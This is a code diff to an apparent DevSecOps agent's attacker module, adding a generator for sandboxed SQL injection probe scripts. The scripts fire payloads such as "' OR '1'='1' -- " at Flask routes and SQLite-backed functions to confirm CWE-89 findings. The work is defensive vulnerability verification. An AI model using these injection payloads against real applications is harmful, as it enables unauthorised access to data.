@@ -1,4 +1,6 @@
 import logging
+import ast
+import json
 from typing import Optional
 from devsecops_agent.agents.base import BaseAgent
 from devsecops_agent.sandbox.base import BaseSandbox
@@ -36,6 +38,11 @@ class AttackerAgent(BaseAgent):
 
     def generate_exploit_script(self, candidate: VulnerabilityCandidate) -> ExploitScript:
         """Prompts LLM to synthesize an exploit test script for the candidate."""
+        if candidate.cwe_id == "CWE-89":
+            probe = self._sqlite_sqli_probe(candidate)
+            if probe:
+                return probe
+
         context = candidate.context
         func_src = context.enclosing_function_source if context else "N/A"
         imports_str = "\n".join(context.imports) if context and context.imports else ""
@@ -58,6 +65,123 @@ class AttackerAgent(BaseAgent):
             schema_cls=ExploitScript,
             system_prompt=self.SYSTEM_PROMPT,
             temperature=0.1
+        )
+
+    def _sqlite_sqli_probe(self, candidate: VulnerabilityCandidate) -> Optional[ExploitScript]:
+        """Exercise common SQLite functions and Flask routes with SQL payloads."""
+        context = candidate.context
+        function_name = context.enclosing_function_name if context else None
+        if not function_name and context and context.enclosing_function_source:
+            try:
+                tree = ast.parse(context.enclosing_function_source)
+                function_name = next(
+                    (node.name for node in ast.walk(tree)
+                     if isinstance(node, (ast.FunctionDef, ast.AsyncFunctionDef))),
+                    None,
+                )
+            except SyntaxError:
+                function_name = None
+
+        target_literal = json.dumps(candidate.target_file)
+        function_literal = json.dumps(function_name or "")
+        code = fr'''import importlib.util
+import re
+import sqlite3
+import sys
+from pathlib import Path
+
+target = Path({target_literal})
+spec = importlib.util.spec_from_file_location("sqli_target", target)
+if spec is None or spec.loader is None:
+    print("PROBE_INCONCLUSIVE: cannot load candidate module")
+    sys.exit(2)
+module = importlib.util.module_from_spec(spec)
+try:
+    spec.loader.exec_module(module)
+except Exception as exc:
+    print(f"PROBE_INCONCLUSIVE: import failed: {{exc}}")
+    sys.exit(2)
+
+string_payload = "' OR '1'='1' -- "
+numeric_payload = "0 OR 1=1 -- "
+app = getattr(module, "app", None)
+route_was_tested = False
+if app is not None and hasattr(app, "test_client"):
+    initializer = getattr(module, "init_db", None)
+    if callable(initializer):
+        initializer()
+    client = app.test_client()
+    route_map = getattr(app, "url_map", None)
+    routes = []
+    if route_map is not None:
+        routes = [rule.rule for rule in route_map.iter_rules()
+                  if "GET" in rule.methods and rule.endpoint == {function_literal}]
+        if not routes and not {function_literal}:
+            routes = [rule.rule for rule in route_map.iter_rules()
+                      if "GET" in rule.methods and rule.rule != "/static/<path:filename>"]
+    for route in routes:
+        route_was_tested = True
+        baseline = client.get(route, query_string={{"username": "__missing_user__"}})
+        attack = client.get(route, query_string={{"username": string_payload}})
+        if baseline.status_code != 200 and attack.status_code == 200:
+            print("CONFIRMED_EXPLOIT: SQL injection changed an absent-user response into a successful lookup")
+            sys.exit(1)
+
+function = getattr(module, {function_literal}, None)
+if callable(function) and not route_was_tested:
+    source = target.read_text(encoding="utf-8")
+    select = re.search(r"SELECT\s+(.+?)\s+FROM\s+([A-Za-z_][A-Za-z0-9_]*)", source, re.I)
+    if not select:
+        print("PROBE_INCONCLUSIVE: could not find the candidate SQLite SELECT query")
+        sys.exit(2)
+    selected = select.group(1).strip()
+    columns = [] if selected == "*" else [part.strip().split()[-1].split(".")[-1] for part in selected.split(",")]
+    where = re.search(r"WHERE\s+([A-Za-z_][A-Za-z0-9_]*)", source, re.I)
+    if where:
+        columns.append(where.group(1))
+    columns = list(dict.fromkeys(name for name in columns if name.isidentifier()))
+    if not columns:
+        columns = ["id", "username", "role"]
+    table = select.group(2)
+    db = sqlite3.connect(":memory:")
+    column_sql = ", ".join(f"{{name}} {{'INTEGER' if name.lower() == 'id' else 'TEXT'}}" for name in columns)
+    db.execute(f"CREATE TABLE {{table}} ({{column_sql}})")
+    placeholders = ", ".join("?" for _ in columns)
+    for index in range(2):
+        values = [index + 1 if name.lower() == "id" else f"probe{{index}}" if i == 0 else "member"
+                  for i, name in enumerate(columns)]
+        db.execute(f"INSERT INTO {{table}} VALUES ({{placeholders}})", values)
+    db.commit()
+    if not hasattr(module, "sqlite3"):
+        module.sqlite3 = sqlite3
+    original_connect = sqlite3.connect
+    module.sqlite3.connect = lambda *args, **kwargs: db
+    try:
+        payload = string_payload if ("= '" in source or '= "' in source) else numeric_payload
+        result = function(payload)
+        parameterized_query = (
+            isinstance(result, tuple) and len(result) == 2
+            and isinstance(result[0], str) and "select" in result[0].lower()
+        )
+        if isinstance(result, (list, tuple)) and len(result) > 1 and not parameterized_query:
+            print("CONFIRMED_EXPLOIT: SQL injection returned multiple controlled database rows")
+            sys.exit(1)
+    except sqlite3.Error as exc:
+        print(f"PROBE_INCONCLUSIVE: candidate database operation failed: {{exc}}")
+        sys.exit(2)
+    finally:
+        module.sqlite3.connect = original_connect
+
+print("NO_EXPLOIT: candidate did not expose injected data")
+sys.exit(0)
+'''
+        return ExploitScript(
+            candidate_id=candidate.id,
+            file_name="exploit_test.py",
+            code=code,
+            entrypoint_command="python exploit_test.py",
+            expected_evidence_pattern="CONFIRMED_EXPLOIT",
+            timeout_seconds=10,
         )
 
     def execute_and_verify(
@@ -87,14 +211,16 @@ class AttackerAgent(BaseAgent):
         evidence_type = EvidenceType.NONE
         output_combined = f"{exec_res.stdout}\n{exec_res.stderr}"
 
-        if exec_res.exit_code == 1 or "CONFIRMED_EXPLOIT" in output_combined:
+        markers = {"CONFIRMED_EXPLOIT", script.expected_evidence_pattern}
+        if any(marker and marker in output_combined for marker in markers):
             is_confirmed = True
             evidence_type = self._classify_evidence(output_combined, candidate)
-        elif exec_res.exit_code != 0 and not exec_res.timed_out:
-            # Check for crash tracebacks
-            if "Traceback (most recent call last)" in output_combined or "Error:" in output_combined:
-                is_confirmed = True
-                evidence_type = EvidenceType.CRASH
+
+        inconclusive = (
+            exec_res.timed_out
+            or (exec_res.exit_code != 0 and not is_confirmed)
+            or "PROBE_INCONCLUSIVE" in output_combined
+        )
 
         report = ExploitReport(
             candidate_id=candidate.id,
@@ -102,8 +228,13 @@ class AttackerAgent(BaseAgent):
             evidence_type=evidence_type,
             script=script,
             execution_result=exec_res,
-            reasoning=f"Attacker script exited with code {exec_res.exit_code}. Confirmed={is_confirmed}.",
-            raw_evidence=output_combined.strip()
+            reasoning=(
+                f"Exploit probe was inconclusive (exit {exec_res.exit_code})."
+                if inconclusive and not is_confirmed
+                else f"Attacker script exited with code {exec_res.exit_code}. Confirmed={is_confirmed}."
+            ),
+            raw_evidence=output_combined.strip(),
+            metadata={"inconclusive": inconclusive and not is_confirmed},
         )
 
         logger.info(
